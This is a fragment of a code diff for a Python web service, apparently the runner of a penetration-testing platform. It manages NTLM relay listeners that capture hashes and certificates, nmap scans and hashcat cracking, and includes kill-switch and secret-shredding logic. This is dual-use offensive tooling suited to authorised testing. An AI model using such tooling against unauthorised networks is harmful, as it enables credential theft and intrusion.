+        return {"sent": True, "returncode": job["returncode"],
+                "argv": relay.build_coerce_argv(request, mask=True), **result}
+
+    @app.post("/relay/{sid}/stop")
+    async def relay_stop(sid: str) -> dict:
+        """Tear the listener down and hand back everything it produced (hashes, PFX bytes base64'd,
+        and the parsed stdout outcome) for the core to ingest, then SHRED the workspace. Called per
+        session by a normal stop AND by the kill switch; safe to call on an already-stopped session."""
+        rec = relays.get(sid)
+        if rec is None:
+            raise HTTPException(404, "unknown relay session")
+        proc = rec.pop("proc", None)
+        if rec["status"] == "listening":
+            rec["status"] = "stopping"  # keep _drain_relay from flagging the kill as an unexpected exit
+        if proc is not None:
+            kill_process_group(proc)
+            with contextlib.suppress(Exception):
+                await proc.wait()
+        workdir = Path(rec["workdir"])
+        try:
+            payload = _relay_collect(rec) if workdir.exists() else {
+                "hashes": [], "pfx": {}, "outcome": relay.parse_relay_outcome(rec["stdout"])}
+        except Exception as exc:
+            # The listener is down and the workspace goes below either way. What it relayed is then
+            # lost to the depot: say so in the payload instead of failing the request, so that the
+            # core closes the session AND warns the operator, rather than either leaving the session
+            # looking live or reporting a clean stop with nothing stored.
+            payload = {"hashes": [], "pfx": {},
+                       "lost": f"the runner could not read the listener's loot back ({type(exc).__name__})"}
+        finally:
+            _shred(workdir)                       # wipe cleartext loot even on a collect error
+            if rec["status"] != "failed":
+                rec["status"] = "stopped"
+            rec["stdout"] = ""                    # drop the in-RAM buffer (it held secrets)
+        return payload
+
+    @app.post("/jobs")
+    async def create_job(request: nmap.NmapRequest) -> dict:
+        # The same gate as every other job. The egress lock matters twice for a scan: the firewall
+        # must be in place, the adapter usable and every target routed through it, or the packets
+        # the lock drops would read as "host down".
+        egress = await _gate(request.targets, nmap.ACTION_CLASS, read=True)
+        interface = egress["interface"]
+
+        job_id = uuid.uuid4().hex[:12]
+        # XML goes to a file so that nmap's standard output is free for its running commentary
+        output = (Path(tempfile.gettempdir()) / f"th-{job_id}.xml").as_posix()
+        argv = nmap.build_argv(request, output=output)
+        argv[1:1] = ["-e", interface, *nmap.live_flags(request)]  # raw packets too leave by the selected adapter only
+        job = {
+            "id": job_id,
+            "status": "running",
+            "argv": argv,
+            "output": output,
+            "live": nmap.new_live(),
+            "stdout": "",
+            "stderr": "",
+            "returncode": None,
+            "started": datetime.now(timezone.utc).isoformat(timespec="seconds"),
+        }
+        jobs[job["id"]] = job
+        task = asyncio.get_running_loop().create_task(run(job, argv, egress))
+        tasks.add(task)
+        task.add_done_callback(tasks.discard)
+        return {"id": job["id"], "argv": argv}
+
+    @app.get("/jobs/{job_id}")
+    async def get_job(job_id: str) -> dict:
+        job = jobs.get(job_id)
+        if job is None:
+            raise HTTPException(404, "unknown job")
+        job["polled"] = time.monotonic()  # when the core last asked: the crack job's watchdog reads it
+        return job
+
+    @app.post("/jobs/{job_id}/cancel")
+    async def cancel_job(job_id: str) -> dict:
+        if jobs.get(job_id) is None:
+            raise HTTPException(404, "unknown job")
+        proc = procs.get(job_id)
+        if proc is None:
+            return {"killed": 0}
+        jobs[job_id]["status"] = "cancelled"
+        kill_process_group(proc)
+        return {"killed": 1}
+
+    @app.post("/cancel")
+    async def cancel() -> dict:
+        killed = 0
+        for job_id, proc in list(procs.items()):
+            jobs[job_id]["status"] = "cancelled"
+            kill_process_group(proc)
+            killed += 1
+        # Live relay listeners are persistent and must die too: an idle listener left up is a live
+        # backdoor on the target network. Shred each one's loot dir as it goes.
+        for sid, rec in list(relays.items()):
+            if rec["status"] in ("listening", "stopping"):
+                rec["status"] = "cancelled"
+                proc = rec.pop("proc", None)
+                if proc is not None:
+                    kill_process_group(proc)
+                    killed += 1
+                _shred(Path(rec["workdir"]))
+                rec["stdout"] = ""
+        return {"killed": killed}
+
+    @app.get("/info")
+    async def info() -> dict:
+        load = _load
+        version = (await _capture("nmap", "--version")).strip().splitlines()
+        hashcat = (await _capture("hashcat", "--version")).strip().splitlines()
+        addresses = load(await _capture("ip", "-j", "addr"))
+        routes = load(await _capture("ip", "-j", "route"))
+        return {
+            "tools": {"nmap": version[0] if version else "not found",
+                      "hashcat": hashcat[0] if hashcat else "not found"},
+            "wordlists": cracker.wordlists(),
+            "interfaces": [
+                {
+                    "name": i.get("ifname"),
+                    "state": i.get("operstate"),
+                    "addresses": [
+                        f"{a.get('local')}/{a.get('prefixlen')}" for a in i.get("addr_info", [])
+                    ],
+                }
+                for i in addresses
+                if i.get("ifname") != "lo"
+            ],
+            "routes": [
+                {"dst": r.get("dst"), "dev": r.get("dev"), "gateway": r.get("gateway")}
+                for r in routes
+            ],
+            "running_jobs": sum(1 for j in jobs.values() if j["status"] == "running"),
+            "egress": await gate(),
+        }
+
+    return app
